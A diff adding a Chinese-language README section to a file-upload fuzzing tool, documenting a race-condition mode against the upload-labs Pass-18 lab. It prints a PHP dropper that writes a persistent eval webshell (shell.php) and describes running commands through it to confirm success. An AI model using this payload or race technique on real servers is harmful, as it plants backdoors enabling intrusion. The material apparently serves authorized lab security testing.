@@ -216,6 +216,44 @@ python3 main.py -v
 3. 在 `upload_fuzz/strategies/__init__.py` 中导入
 4. 在 `upload_fuzz/core/factory.py` 的 `_register_default_strategies` 中注册
 
+## 条件竞争模式（Pass-18）
+
+`--race-mode` 专门用于测试条件竞争漏洞（如 upload-labs Pass-18）。
+
+### 原理
+
+服务器端逻辑：
+1. `move_uploaded_file()` 先将上传文件保存到目录
+2. 检查文件是否合法（后缀名等）
+3. 不合法则 `unlink()` 删除文件
+
+竞争利用：在文件保存到被删除之间的极短窗口内，通过高频访问触发 PHP 执行。
+
+### 使用的 WebShell
+
+```php
+<?php fputs(fopen('shell.php','w'),'<?php @eval($_POST["pass"]) ?>'); ?>
+```
+
+一旦被执行，会在当前目录创建持久的 `shell.php` 后门文件。
+
+### 使用方式
+
+```bash
+# 基本用法（20线程 × 50轮）
+python3 main.py --race-mode
+
+# 自定义并发数和轮数
+python3 main.py --race-mode --race-threads 50 --race-rounds 100
+```
+
+### 验证
+
+成功后会自动验证：
+1. 检查 `shell.php` 是否存在（返回 200）
+2. POST 请求 `shell.php` 执行 `echo "RACE_OK"` 确认 PHP 可执行
+3. 成功则提示 shell.php 的 URL 连接信息
+
 ## 注意事项
 
 - 本工具仅供授权安全测试使用，请勿用于非法用途
